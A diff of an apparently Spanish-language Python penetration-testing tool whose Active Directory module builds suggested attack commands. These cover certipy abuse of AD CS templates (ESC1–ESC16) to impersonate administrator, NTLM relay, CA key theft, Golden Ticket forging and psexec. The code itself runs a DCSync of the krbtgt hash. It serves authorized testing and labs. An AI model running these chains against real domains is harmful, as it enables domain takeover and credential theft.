+                    f"{pc}$@{domain} -p {pc_pass!r} -ca CA_NAME -template TEMPLATE -dc-ip {ip} -upn "
+                    f"administrator@{domain} -sid DOMAIN_SID-500' (sustituye CA_NAME/TEMPLATE de la "
+                    "salida de 'certipy find' y DOMAIN_SID por el SID real del dominio — el -sid es "
+                    "obligatorio en DCs parcheados, sin él 'certipy auth' puede fallar aunque el cert se "
+                    f"emita). Luego 'certipy auth -pfx administrator.pfx -dc-ip {ip}' da el hash de "
+                    f"administrator. Limpieza: quien crea '{pc}$' NO puede borrarla (solo deshabilitarla) "
+                    "hasta tener privilegio suficiente — bórrala entonces con el mismo módulo y "
+                    "DELETE=True. Todo paso MANUAL, palantir no encadena nada de esto.")
+            # G6: ESC11 — relay NTLM al endpoint RPC (ICPR) de la CA sin cifrado forzado.
+            # Necesita COACCIÓN de una cuenta de equipo/DC (PetitPotam/Coercer) hacia el host
+            # del atacante; certipy relay reenvía esa autenticación a la CA para que emita un
+            # cert de la víctima. Paso activo (coerción) → solo sugerencia.
+            if "ESC11" in escs:
+                res["next"].append(
+                    f"certipy relay -target 'rpc://{ip}' -ca {_ca0}   # ESC11: relay NTLM al RPC/ICPR de la "
+                    "CA — coacciona a una cuenta de equipo/DC (PetitPotam/Coercer) hacia tu host para que su "
+                    "autenticación emita un cert; luego 'certipy auth -pfx <victima>.pfx' (paso MANUAL/activo)")
+            # G7: ESC13 — la plantilla tiene una Issuance Policy ligada a un grupo AD
+            # (msDS-OIDToGroupLink): el cert emitido CONCEDE la pertenencia a ese grupo al
+            # autenticar. No hay flag especial — se pide normal y el OID/grupo se ve en la
+            # salida de 'certipy find'. (NO se inventa un '-oids' que certipy no tiene.)
+            if "ESC13" in escs:
+                res["next"].append(
+                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
+                    f"-dc-ip {ip}   # ESC13: la plantilla liga una issuance policy a un grupo AD (OID "
+                    "msDS-OIDToGroupLink); el cert emitido concede ESA pertenencia al autenticar — mira el "
+                    "OID/grupo exacto en la salida de 'certipy find' (paso MANUAL)")
+            # G9: ESC3 — plantilla de AGENTE de inscripción (EKU Certificate Request Agent).
+            # Flujo de DOS pasos que el 'certipy req' genérico de arriba NO cubre: 1) pides un
+            # cert de agente con la plantilla ESC3; 2) con ESE .pfx pides un cert EN NOMBRE DE
+            # otro (-on-behalf-of 'NETBIOS\administrator') contra una plantilla que admita agente
+            # (p. ej. 'User'). Hace falta Enroll en AMBAS plantillas. -on-behalf-of usa el dominio
+            # NetBIOS con contrabarra (se aproxima con la 1ª etiqueta DNS en mayúsculas; ajústalo
+            # si el NetBIOS difiere). Sintaxis confirmada (certipy/hackingarticles), no asumida.
+            if "ESC3" in escs:
+                res["next"].append(
+                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
+                    f"-dc-ip {ip}   # ESC3 paso 1/2: pide el cert de AGENTE de inscripción (sale "
+                    f"{(u or 'user')}.pfx) (paso MANUAL)")
+                res["next"].append(
+                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template User "
+                    f"-on-behalf-of '{_nb}\\administrator' -pfx {shlex.quote((u or 'user'))}.pfx -dc-ip {ip}   "
+                    "# ESC3 paso 2/2: con el .pfx de agente pide un cert EN NOMBRE DE administrator (sale "
+                    f"administrator.pfx) → 'certipy auth -pfx administrator.pfx -dc-ip {ip}'. Necesitas Enroll "
+                    "en la plantilla ESC3 Y en la destino ('User'); ajusta NETBIOS si difiere (cadena MANUAL)")
+            # G10: ESC4 — tienes derechos de ESCRITURA sobre la plantilla. certipy la REESCRIBE a
+            # un estado tipo ESC1 ('-write-default-configuration') y luego se explota como ESC1.
+            # OJO: esto MODIFICA la plantilla en AD (no es solo lectura) → paso activo, nunca se
+            # ejecuta aquí. El flag del respaldo del config varía por versión ('-save-old' /
+            # '-save-configuration') → consulta 'certipy template -h' y RESTAURA al terminar. El
+            # 'certipy req' genérico de arriba NO lleva -upn para ESC4, por eso se detalla aquí.
+            if "ESC4" in escs:
+                res["next"].append(
+                    f"certipy template -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -template {_tpl0} "
+                    f"-write-default-configuration -dc-ip {ip}   # ESC4 paso 1/2: REESCRIBE la plantilla a "
+                    "ESC1 (MODIFICA AD — respalda antes el config; el flag varía por versión: "
+                    "'certipy template -h') (paso MANUAL, activo)")
+                res["next"].append(
+                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
+                    f"-upn administrator@{domain} -dc-ip {ip}   # ESC4 paso 2/2: ya es ESC1 → pide el cert "
+                    f"suplantando a administrator (sale administrator.pfx) → 'certipy auth -pfx "
+                    f"administrator.pfx -dc-ip {ip}'. RESTAURA la plantilla al acabar (cadena MANUAL)")
+            # G11: ESC2 — plantilla con EKU 'Any Purpose' (o sin EKU): el cert vale para CUALQUIER
+            # fin, así que sirve de AGENTE de inscripción igual que ESC3. Cadena de DOS pasos
+            # (on-behalf-of) que el 'certipy req' genérico de arriba NO cubre. Verbatim de la wiki
+            # de certipy (certipy no admite -p por fichero; va literal en el argv).
+            if "ESC2" in escs:
+                res["next"].append(
+                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
+                    f"-dc-ip {ip}   # ESC2 paso 1/2: pide el cert (EKU Any Purpose/sin EKU → vale para todo, "
+                    f"incl. de agente) → sale {(u or 'user')}.pfx (paso MANUAL)")
+                res["next"].append(
+                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template User "
+                    f"-pfx {shlex.quote((u or 'user'))}.pfx -on-behalf-of '{_nb}\\administrator' -dc-ip {ip}   "
+                    "# ESC2 paso 2/2: úsalo como agente para pedir EN NOMBRE DE administrator → "
+                    f"administrator.pfx → 'certipy auth -pfx administrator.pfx -dc-ip {ip}' (ajusta NETBIOS si "
+                    "difiere; cadena MANUAL)")
+            # G12: ESC9 — msPKI-Enrollment-Flag con NO_SECURITY_EXTENSION: el cert emitido NO lleva
+            # el SID (szOID_NTDS_CA_SECURITY_EXT), así que con binding débil en el DC el mapeo va por
+            # UPN. Necesitas CONTROL de una cuenta 'víctima' inscribible (GenericWrite para cambiarle
+            # el UPN, o shadow creds para su TGT). Flujo verbatim de la wiki de certipy: cambiar el
+            # UPN de la víctima al sAMAccountName del objetivo ('administrator', SIN @dominio), pedir
+            # el cert como ella, RESTAURAR el UPN, y auth con -username/-domain (el cert no trae SID).
+            if "ESC9" in escs:
+                res["next"].append(
+                    f"certipy account -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -upn administrator "
+                    "-user VICTIMA update   # ESC9 paso 1/3: necesitas CONTROL de una cuenta VICTIMA inscribible "
+                    "(GenericWrite/shadow). Antes 'certipy account ... -user VICTIMA read' APUNTA su UPN real; "
+                    "aquí pones su UPN = sAMAccountName del objetivo ('administrator', SIN @dominio)")
+                res["next"].append(
+                    f"KRB5CCNAME=VICTIMA.ccache certipy req -k -dc-ip {ip} -ca {_ca0} -template {_tpl0}   # ESC9 "
+                    "paso 2/3: pide el cert COMO la víctima (UPN=administrator; el cert sale SIN SID) → "
+                    "administrator.pfx. Si no tienes su pass, antes 'certipy shadow ... -account VICTIMA auto' "
+                    "saca su TGT (VICTIMA.ccache)")
+                res["next"].append(
+                    f"certipy account -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -upn VICTIMA@{domain} "
+                    f"-user VICTIMA update   # ESC9 paso 3/3: RESTAURA el UPN original de la víctima (¡no lo dejes "
+                    f"cambiado!), luego 'certipy auth -dc-ip {ip} -pfx administrator.pfx -username administrator "
+                    f"-domain {domain}' → hash NT de administrator (cadena MANUAL)")
+            # G13: ESC15 — EKUwu (CVE-2024-49019): plantilla schema v1 con 'enrollee supplies subject'
+            # en una CA SIN el parche de nov-2024. Se inyecta una Application Policy arbitraria con
+            # '-application-policies' (UN guion, valor por nombre — verbatim de la wiki de certipy).
+            # Escenario A: inyectas 'Client Authentication' + SAN administrator → cert directo.
+            # Escenario B: inyectas 'Certificate Request Agent' y luego on-behalf-of (como ESC3).
+            if "ESC15" in escs:
+                res["next"].append(
+                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
+                    f"-upn administrator@{domain} -sid DOMAIN_SID-500 -application-policies 'Client Authentication' "
+                    f"-dc-ip {ip}   # ESC15/EKUwu (CA SIN parche nov-2024) escenario A: inyecta la policy de auth "
+                    "cliente en la plantilla v1 + SAN administrator → administrator.pfx → 'certipy auth -pfx "
+                    f"administrator.pfx -dc-ip {ip}' (sustituye DOMAIN_SID por el SID real; paso MANUAL)")
+                res["next"].append(
+                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
+                    f"-application-policies 'Certificate Request Agent' -dc-ip {ip}   # ESC15 escenario B: inyecta "
+                    f"la policy de AGENTE → luego 'certipy req ... -template User -pfx {(u or 'user')}.pfx "
+                    f"-on-behalf-of '{_nb}\\administrator'' y 'certipy auth -pfx administrator.pfx' (cadena MANUAL)")
+            # G14: ESC16 — la extensión de seguridad (SID) está desactivada en TODA la CA (no en una
+            # plantilla): mismo flujo UPN-swap que ESC9 pero vale CUALQUIER plantilla de auth cliente.
+            if "ESC16" in escs:
+                res["next"].append(
+                    f"certipy account -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -upn administrator@{domain} "
+                    "-user VICTIMA update   # ESC16: la CA omite el SID en TODOS los certs → como ESC9 a nivel CA "
+                    "(cualquier plantilla de auth cliente, p.ej. 'User', sirve). Cadena: 'account ... -user VICTIMA read' "
+                    f"(apunta UPN) → este update → 'KRB5CCNAME=VICTIMA.ccache certipy req -k -dc-ip {ip} -ca {_ca0} "
+                    f"-template {_tpl0}' → 'account ... -upn VICTIMA@{domain} ... update' RESTAURA → 'certipy auth "
+                    f"-dc-ip {ip} -pfx administrator.pfx -username administrator -domain {domain}'. UPN COMPLETO "
+                    "('administrator@dominio', no pelado): el pelado dio constraint-violation en vivo (fluffy). "
+                    "Necesita control de una víctima inscribible (cadena MANUAL)")
+            # ESC7 (+ G8 certsync): eres CA manager (ManageCA/ManageCertificates). Flujo
+            # multi-paso con 'certipy ca' (add-officer → habilitar SubCA → pedir → aprobar tu
+            # propia petición). Con la clave de la CA respaldada ('certipy ca -backup') puedes
+            # forjar certs y volcar el NTDS completo SIN DRSUAPI con certsync (golden cert).
+            # Todo activo/cualitativo → solo sugerencia, nunca encadenado.
+            if "ESC7" in escs:
+                res["next"].append(
+                    f"certipy ca -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -ca {_ca0} "
+                    f"-add-officer {shlex.quote(u or 'user')}   # ESC7: eres CA manager — añádete officer, "
+                    "luego '-enable-template SubCA', 'certipy req ... -template SubCA' (dará denegado → saca "
+                    "el request ID), 'certipy ca ... -issue-request <ID>' y 'certipy req ... -retrieve <ID>' "
+                    "(cadena MANUAL)")
+                res["next"].append(
+                    f"certipy ca -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -ca {_ca0} -backup   "
+                    f"# ESC7 (G8): respalda cert+clave de la CA; con ellos, certsync -u {shlex.quote(u)} {shown_sec} "
+                    f"-d {domain} -dc-ip {ip} -dns-tcp vuelca TODO el NTDS forjando golden certs (sin DRSUAPI) "
+                    "— paso MANUAL/cualitativo")
+        elif re.search(r"Certificate Authorities", out or ""):
+            res["findings"].append(("info", "AD CS presente (hay CA) pero 'certipy find -vulnerable' no marcó plantillas vulnerables evidentes"))
+        # G15: certipy find NO detecta ESC5/ESC10/ESC12/ESC14 (lo dice su propia doc): si hay CA,
+        # recuérdalo para revisarlos A MANO — son justo los que un 'certipy find' limpio NO descarta.
+        # Un SOLO next (no uno por ESC) para no inflar el informe. Se emite tanto si hubo plantillas
+        # vulnerables como si no, porque estos cuatro van por otra vía (registro/ACLs/atributos).
+        if escs or re.search(r"Certificate Authorities", out or ""):
+            res["next"].append(
+                f"# AD CS presente: 'certipy find' NO detecta ESC5/ESC10/ESC12/ESC14 — míralos A MANO. "
+                f"ESC10 (registro del DC CertificateMappingMethods/StrongCertificateBindingEnforcement débil → "
+                f"mismo UPN-swap que ESC9 pero auth Schannel: 'certipy auth -pfx X.pfx -dc-ip {ip} -ldap-shell'). "
+                f"ESC5 (ACL escribible en objetos PKI: objeto-equipo de la CA, contenedor NTAuthCertificates → "
+                f"control de la PKI; míralo con BloodHound/dacledit). ESC14 (escritura en altSecurityIdentities "
+                f"de una víctima → mapeo explícito; mira ese atributo por LDAP/BloodHound, certipy no lo explota). "
+                f"ESC12 (shell en el host de la CA: clave en YubiHSM + PIN en registro) (paso MANUAL)")
+    elif certipy and not domain:
+        res["next"].append(
+            f"certipy find -u {shlex.quote(u)}@DOMINIO {certipy_shown_sec} -dc-ip {ip} -vulnerable -stdout   # "
+            "AD CS: plantillas vulnerables (ESC1-8) — dominio aún no confirmado en este punto, sustituye DOMINIO")
+    else:
+        res["missing"].append("certipy")
+        # G3: sin certipy, pero con ldapsearch (dependencia ya existente) + dominio conocido
+        # → enum de plantillas AD CS por LDAP puro (ldapsearch + nxc -M adcs + msf
+        # ldap_esc_vulnerable_cert_finder). Solo SUGERENCIAS (texto), nada se ejecuta aquí.
+        if domain and have("ldapsearch"):
+            res["next"].extend(_adcs_ldap_recon_cmds(ip, u, domain, shown_sec))
+    # ACLs de objetos de alto valor (dacledit -action read, impacket): SOLO LECTURA, no
+    # se parsea aquí (sería decodificar un SECURITY_DESCRIPTOR binario en Python puro,
+    # ver el comentario del DCSync-rights check justo abajo sobre por qué se evita) —
+    # se deja como sugerencia para que el operador lo mire a mano en los objetos de más
+    # valor (raíz del dominio, Domain Admins, krbtgt, AdminSDHolder): un GenericAll/
+    # WriteDACL/WriteOwner/GenericWrite ahí, en un trustee inesperado, es casi tan
+    # directo como un DCSync. Sintaxis confirmada en el código fuente de dacledit.py:
+    # 'read' es la acción por defecto, el objetivo va con -target/-target-dn.
+    if domain:
+        dom_dn = ",".join(f"DC={p}" for p in domain.split("."))
+        dacl_hs = "-hashes *** " if is_hash else ""
+        dacl_krb = "-k " if use_krb else ""
+        res["next"].append(
+            f"{_impacket_suggest_bin('dacledit')} -target 'Domain Admins' {dacl_hs}{dacl_krb}{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)} "
+            f"-dc-ip {ip}   # ACL de 'Domain Admins' — repite cambiando -target por "
+            f"'{dom_dn}' (raíz del dominio), 'krbtgt' y 'CN=AdminSDHolder,CN=System,{dom_dn}' — busca "
+            "GenericAll/WriteDACL/WriteOwner/GenericWrite/AllExtendedRights en un trustee que no sea "
+            "un grupo integrado (paso MANUAL, solo lectura)")
+        # BadSuccessor (dMSA, 2025): ¿algún trustee tiene en alguna OU los derechos para crear un
+        # dMSA (msDS-DelegatedManagedServiceAccount) que suplante a OTRA cuenta? Solo aplica con un
+        # DC Windows Server 2025 (esquema dMSA) — nxc igual enumera las OUs aunque no haya ninguno
+        # (confirmado en su código fuente, nxc/modules/badsuccessor.py: sigue aunque no encuentre
+        # un DC 2025, "Enumerate dMSA objects anyway"). Módulo de SOLO LECTURA (decodifica el
+        # SECURITY_DESCRIPTOR de cada OU, no escribe nada) — no reimplementado aquí (parsear ACLs
+        # binarios en Python puro es justo lo que se evita arriba con dacledit.py) — sugerencia
+        # MANUAL, no se ejecuta solo.
+        res["next"].append(
+            f"nxc ldap {ip} {shown_auth} -M badsuccessor   "
+            "# BadSuccessor (CVE pendiente, técnica 2025): ¿algún trustee puede crear un dMSA que "
+            "suplante a otra cuenta en alguna OU? Solo explotable con un DC Windows Server 2025 — "
+            "el propio módulo lo indica si no hay ninguno. Solo lectura (ACLs), paso MANUAL")
+    # DCSync-rights check: ¿tiene esta cuenta los derechos de replicación
+    # (DS-Replication-Get-Changes + -All) que hacen falta para un DCSync? En vez de
+    # parsear el ACL del dominio (SECURITY_DESCRIPTOR binario, caro de decodificar en
+    # Python puro), se comprueba el derecho DIRECTAMENTE intentando el propio DCSync —
+    # pero SOLO de la cuenta krbtgt (-just-dc-user), no el NTDS completo: es la MISMA
+    # diferencia cualitativa que ya separa LAPS/certipy (solo lectura puntual) del
+    # volcado de NTDS que palantir nunca encadena solo (ver comentario de certipy
+    # arriba) — aquí se confirma el derecho con UN hash,
+    # no se vacía el dominio entero. Sin derechos, secretsdump falla limpio
+    # (RPC_S_ACCESS_DENIED) y no imprime la línea de krbtgt.
+    secretsdump = _secretsdump_bin()
+    if secretsdump and domain:
+        # pass-the-hash: impacket-secretsdump hace 'options.hashes.split(":")' → EXIGE el
+        # formato 'LM:NT'. Se EJECUTABA '-hashes <NT>' SIN los dos puntos (visto en vivo en
+        # fluffy.htb/commands.log L1800) → ValueError "not enough values to unpack" y el probe
+        # de DCSync REVENTABA antes de conectar (fallo silencioso: parecía "sin DCSync" por
+        # argumento malformado, no por acceso denegado). Se paddea con el LM vacío igual que
+        # GetUserSPNs/GetNPUsers (ver _LM_HASH_EMPTY arriba).
+        # use_krb (NTLM restringido en el DC): mismo arreglo que GetUserSPNs/GetNPUsers arriba —
+        # sin '-k' aquí secretsdump negocia NTLM y falla, y el DCSync-check se reportaba en
+        # silencio como "sin derechos" (falso negativo) en vez de "no se pudo comprobar".
+        auth_s = (["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else []) + (["-k"] if use_krb else [])
+        real_target = f"{domain}/{u}:{'' if is_hash else (secret or '')}@{ip}"
+        shown_target = f"{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)}@{ip}"
+        shown_hs = "-hashes *** " if is_hash else ""   # misma convención que GetUserSPNs/GetNPUsers
+        shown_krb = "-k " if use_krb else ""
+        rc, out = _run_capture_retry(
+            [secretsdump] + auth_s + ["-just-dc-user", "krbtgt", "-target-ip", ip, real_target],
+            timeout=90, quiet=True)
+        krbtgt_hash = _secretsdump_hash(out, "krbtgt")
+        # El nombre MOSTRADO (step y next) es el MISMO binario ya resuelto arriba
+        # (`secretsdump`), no un "secretsdump.py" fijo — bug real confirmado por un
+        # operador en Kali: el paso que de verdad se ejecutó usa el binario correcto
+        # (impacket-secretsdump, ahí resuelto), pero el texto mostrado/sugerido decía
+        # siempre "secretsdump.py", un nombre que ese Kali no tiene instalado así.
+        _step(res, f"{secretsdump} {shown_hs}{shown_krb}-just-dc-user krbtgt -target-ip {ip} {shown_target}",
+              bool(krbtgt_hash), mask(out),
+              note="DCSync: ¿tiene esta credencial derechos de replicación (DS-Replication-Get-Changes"
+                   "[-All])? Solo se pide el hash de krbtgt (no el NTDS completo) para confirmar el "
+                   "derecho sin hacer el volcado masivo")
+        if krbtgt_hash:
+            res["findings"].append(("critica",
+                f"LDAP (cred {u}): ¡DCSync permitido! — se replicó la cuenta krbtgt con esta "
+                f"credencial (-just-dc-user krbtgt, ejecutado arriba) y se recuperó su hash: "
+                f"{krbtgt_hash}. Es la llave maestra del dominio → Golden Ticket (forja tickets "
+                "para CUALQUIER usuario) o volcado COMPLETO de NTDS (paso MANUAL)"))
+            res["next"].append(
+                f"{secretsdump} {shown_hs}{shown_krb}-just-dc {shown_target}   # DCSync confirmado arriba: "
+                "vuelca TODO NTDS (paso MANUAL de alto impacto, no se encadena solo)")
+            # P7-A (operator-asked): el Golden Ticket es una cadena MANUAL completa — forjar →
+            # usar — con el hash de krbtgt YA puesto. Antes solo se nombraba 'ticketer.py' sin el
+            # comando entero; faltaban el SID del dominio (cómo sacarlo) y el paso de USAR el ticket.
+            res["next"].append(
+                f"impacket-lookupsid {shown_krb}{shown_target}   # saca el SID del dominio (1ª línea: "
+                "'[*] Domain SID is: S-1-5-21-…') — ticketer lo necesita para forjar el ticket")
+            res["next"].append(
+                f"impacket-ticketer -nthash {krbtgt_hash} -domain-sid DOMAIN_SID -domain {domain} "
+                "Administrator   # forja el Golden Ticket para 'Administrator' (sustituye DOMAIN_SID por "
+                "el de lookupsid) → crea Administrator.ccache en el directorio actual")
+            res["next"].append(
+                f"KRB5CCNAME=Administrator.ccache impacket-psexec -k -no-pass {domain}/Administrator@NETBIOS-DEL-DC.{domain}"
+                f"   # usa el ticket forjado: shell en el DC por Kerberos (necesita el FQDN del DC en "
+                f"/etc/hosts y el reloj sincronizado: sudo ntpdate {ip})")
+        else:
+            # AD#4: ESTA credencial no hace DCSync (lo normal). Pero QUIÉN sí puede (derechos
+            # de replicación en la raíz del dominio) es una vía directa a DA: si controlas —o
+            # puedes controlar— uno de esos principals, es DCSync. Resolverlo exige leer el
+            # nTSecurityDescriptor de la raíz (SD binario → no en Python puro, igual que
+            # RBCD/ESC5): se delega la enumeración a BloodHound/daclread. Solo lectura; un
+            # único next-step para no inflar el informe.
+            if _add_once(res, "info",
+                         f"AD (cred {u}): esta credencial NO tiene DCSync (probado arriba). Enumera QUIÉN sí "
+                         "lo tiene (DS-Replication-Get-Changes[-All] en la raíz del dominio): si controlas o "
+                         "puedes apropiarte de uno de esos principals, es DCSync → compromiso del dominio",
+                         "dcsync-principals-enum", seen):
+                res["next"].append(
+                    f"nxc ldap {ip} {shown_auth} -M daclread -o TARGET_DN={shlex.quote(base_dn.upper())} "
+                    "ACTION=read RIGHTS=DCSync   # ¿QUIÉN tiene derechos de replicación (DCSync) sobre la raíz "
+                    "del dominio? — principals no estándar ahí = vía a DA si los controlas (solo lectura)")
+                res["next"].append(
+                    "# en BloodHound: 'Find Principals with DCSync Rights' (query preconstruida) — cruza el "
+                    "resultado con las cuentas que ya controlas o sobre las que tienes ACEs; si hay camino, "
+                    "'bloodyAD ... add dcsync ME' (si tienes WriteDacl sobre el dominio) o apodérate del principal")
+    elif secretsdump and not domain:
+        res["next"].append(
+            f"{secretsdump} -just-dc-user krbtgt DOMINIO/{shlex.quote(u)}:*** @{ip}   # DCSync-rights "
+            "check — dominio aún no confirmado en este punto, sustituye DOMINIO")
+    else:
+        res["missing"].append("impacket-secretsdump")
+    # adidnsdump: vuelca el DNS interno del dominio vía LDAP con la MISMA credencial —
+    # no depende de que la zona permita AXFR (fp_dns_nameservers sí, y suele fallar
+    # contra un DC bien configurado); con una cuenta de dominio cualquiera basta para
+    # leer los registros vía LDAP. Flags/formato de salida confirmados en el código
+    # fuente de adidnsdump (dnsdump.py): '-p' acepta contraseña O hash 'LM:NT', y
+    # vuelca a '--outfile' en 'type,name,value' (sin cabecera "éxito" parseable más
+    # allá de contar filas del CSV resultante).
+    adidnsdump = _adidnsdump_bin()
+    if adidnsdump and domain:
+        dns_outfile = str(base / "adidnsdump_records.csv") if base else "adidnsdump_records.csv"
+        adns_user = f"{domain}\\{u}"
+        adns_pw = f"{_LM_HASH_EMPTY}:{secret}" if is_hash else (secret or "")
+        _run_capture_retry(
+            [adidnsdump, "-u", adns_user, "-p", adns_pw, "--outfile", dns_outfile, f"ldap://{ip}"],
+            timeout=90, quiet=True)
+        dns_recs = []
+        try:
+            with open(dns_outfile, encoding="utf-8") as fh:
+                dns_recs = _parse_adidnsdump_csv(fh.read())
+        except OSError as _swallowed:
+            _dbg('no pude leer el volcado DNS', _swallowed)
+        adns_shown = f"adidnsdump -u {shlex.quote(adns_user)} -p *** --outfile {dns_outfile} ldap://{ip}"
+        _step(res, adns_shown, bool(dns_recs), f"{len(dns_recs)} registro(s) en {dns_outfile}",
+              note="DNS interno del dominio vía LDAP (no depende de AXFR) — equipos/servicios que ni "
+                   "nmap ni el footprint pasivo habían visto")
+        if dns_recs:
+            sample = ", ".join(f"{t} {n}" for t, n, _v in dns_recs[:8])
+            more = f" (+{len(dns_recs) - 8} más)" if len(dns_recs) > 8 else ""
+            res["findings"].append(("info",
+                f"LDAP (cred {u}): adidnsdump — {len(dns_recs)} registro(s) DNS interno(s) → {dns_outfile} — {sample}{more}"))
+    elif adidnsdump and not domain:
+        res["next"].append(
+            f"adidnsdump -u DOMINIO\\\\{shlex.quote(u)} -p *** ldap://{ip}   # DNS interno vía LDAP — "
+            "dominio aún no confirmado en este punto, sustituye DOMINIO")
+    else:
+        res["missing"].append("adidnsdump")
+    # Con UNA credencial de dominio válida, el siguiente paso de oro es BloodHound
+    # (rutas de ataque a Domain Admin). Credencial REAL rellenada ('shown_sec' respeta
+    # --hide-secrets): antes salía un '-p PASS' literal que no autenticaba (bug en vivo).
+    res["next"].append(f"nxc ldap {ip} -u {shlex.quote(u)} {shown_sec}{kb} --bloodhound -c All --dns-server {ip}   # recolecta para BloodHound (rutas a Domain Admin)")
+    # ldeep: volcado LDAP OFFLINE de un tiro (users/groups/deleg/gpo/trusts/adcs → ~40 JSON) sin
+    # neo4j — alternativa/complemento a BloodHound para labs sin GUI o para grep rápido (idea de linWinPwn).
+    _dom = domain or "DOMINIO"
+    _ldeep_out = str(base / "ldeep") if base else "ldeep_out"
+    res["next"].append(f"ldeep ldap -u {shlex.quote(u)} {shown_sec} -d {_dom} -s ldap://{ip} all {_ldeep_out}   # volcado LDAP OFFLINE completo (sin neo4j) — alternativa/complemento a BloodHound")
+    # SCCM/MECM: superficie de escalada/lateral muy común que el recon AD clásico ignora. Enum pasiva
+    # por LDAP (contenedor System Management); si aparece, sccmhunter enumera MPs/sitios (recon, no explota).
+    res["next"].append(f"nxc ldap {ip} -u {shlex.quote(u)} {shown_sec} -M sccm   # ¿SCCM/MECM en el dominio? enum pasiva (luego: sccmhunter find -u {shlex.quote(u)} {shown_sec} -d {_dom} -dc-ip {ip})")
+
+
+def _creds_enum_fix_certipy_bin(res):
+    """Reescribe el binario 'certipy' mostrado en los comandos pasteables al que de verdad hay instalado (certipy-ad en Kali) — ver _creds_enum."""
+    # Binario de Certipy: en Kali el paquete 'certipy-ad' instala el comando 'certipy-ad'; por
+    # pip ('pip install certipy-ad') el comando queda como 'certipy'. Es el MISMO tool (ly4k).
+    # Los comandos certipy mostrados estaban hardcodeados como 'certipy ...', así que en una Kali
+    # con 'certipy-ad' el operador copiaba 'certipy find' → command not found (visto en vivo:
+    # fluffy usa certipy-ad). Se reescribe el binario MOSTRADO al que de verdad hay instalado,
+    # solo en los comandos pasteables (next, steps.cmd y los cmds adjuntos a hallazgos); las
+    # CLAVES de _cmd_for y el texto de los hallazgos se dejan intactos (quick_wins casa por ahí).
+    _has_certipy = (any("certipy" in n for n in res["next"])
+                    or any("certipy" in s.get("cmd", "") for s in res["steps"]))
+    if _has_certipy:
+        _cbin = certipy_bin()
+        _cname = os.path.basename(_cbin) if _cbin else "certipy-ad"
+        # solo binarios de la familia certipy real (certipy-ad); 'certipy' ya es correcto y un
+        # nombre de test tipo 'FAKE_CERTIPY' no debe disparar la reescritura.
+        if _cname != "certipy" and _cname.startswith("certipy"):
+            _crx = re.compile(r"\bcertipy\b(?!-ad)")   # no re-sufija 'certipy-ad' → 'certipy-ad-ad'
+            res["next"] = [_crx.sub(_cname, n) for n in res["next"]]
+            for _st in res["steps"]:
+                if "certipy" in _st.get("cmd", ""):
+                    _st["cmd"] = _crx.sub(_cname, _st["cmd"])
+            for _k in res.get("_cmd_for", {}):
+                res["_cmd_for"][_k] = [_crx.sub(_cname, c) for c in res["_cmd_for"][_k]]
+
+
 def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, dp, base, seen=None, domain=None,
                  use_krb=False, dc_host=None):
     """Fase 5d — enumeración de SOLO LECTURA por SMB/LDAP USANDO la credencial aportada que
@@ -15553,1514 +17104,12 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
 
     try:
         if np == "smb":
-            rc, out = _run_capture_retry([nxc, "smb", ip] + A() + ["--shares"], timeout=120, quiet=True)
-            _step(res, f"{nxc} smb {ip} {shown_auth} --shares", _nxc_ok(out), mask(out),
-                  note=f"comparticiones y permisos CON la credencial de «{u}» (no como null/guest)")
-            readable = _smb_readable_shares(out)
-            if readable:
-                res["findings"].append(("alta", f"SMB (cred {u}): share(s) legible(s) — {', '.join(readable[:8])}"))
-            if re.search(r"\bWRITE\b", out):
-                res["findings"].append(("alta", f"SMB (cred {u}): al menos un share ESCRIBIBLE (WRITE)"))
-            # --users/--pass-pol/--rid-brute son SAMR/LSA sobre el SAM → funcionan TAMBIÉN contra un
-            # SMB/Samba SUELTO (no-DC): ahí enumeran las cuentas LOCALES (el "dominio" SAMR de una
-            # máquina de workgroup es su propio SAM). Por eso ya NO se capan con is_dc — en un DC dan
-            # las del dominio, en un host suelto las locales; ambas valen (RID cycling sobre todo, que
-            # saca usuarios aunque --users esté capado). (--groups NO: nxc 1.5.1 lo movió al protocolo
-            # ldap, '[-] [REMOVED]'; va por LDAP más abajo.)
-            # LDAP (_CREDS_PROTO_PRIORITY lo prueba ANTES que SMB) ya puede haber sacado la lista
-            # COMPLETA de usuarios del dominio con esta o con otra credencial/ejecución (este run,
-            # o un --resume anterior — ver el seed de `seen` en provided_creds_check) — y por LDAP
-            # tarda segundos, mientras que por SMB/SAMR (--users y sobre todo --rid-brute, que
-            # cicla RID a RID por IPC$) puede tardar varios minutos contra un AD con miles de
-            # cuentas (confirmado en vivo). Si ya la tenemos, SMB se la salta — con ACLs estándar
-            # de AD cualquier cuenta de dominio ve la misma lista — y solo deja la política de
-            # contraseñas (--pass-pol: SMB-específico, no lo sustituye LDAP). Es una asunción, no
-            # una certeza: si LDAP no la consiguió (0 resultados, acceso LDAP restringido) SMB
-            # sigue intentándolo igual de fallback, y si sospechas que ESTA cuenta ve más por SMB
-            # que lo ya visto, el aviso deja el comando manual para forzarlo.
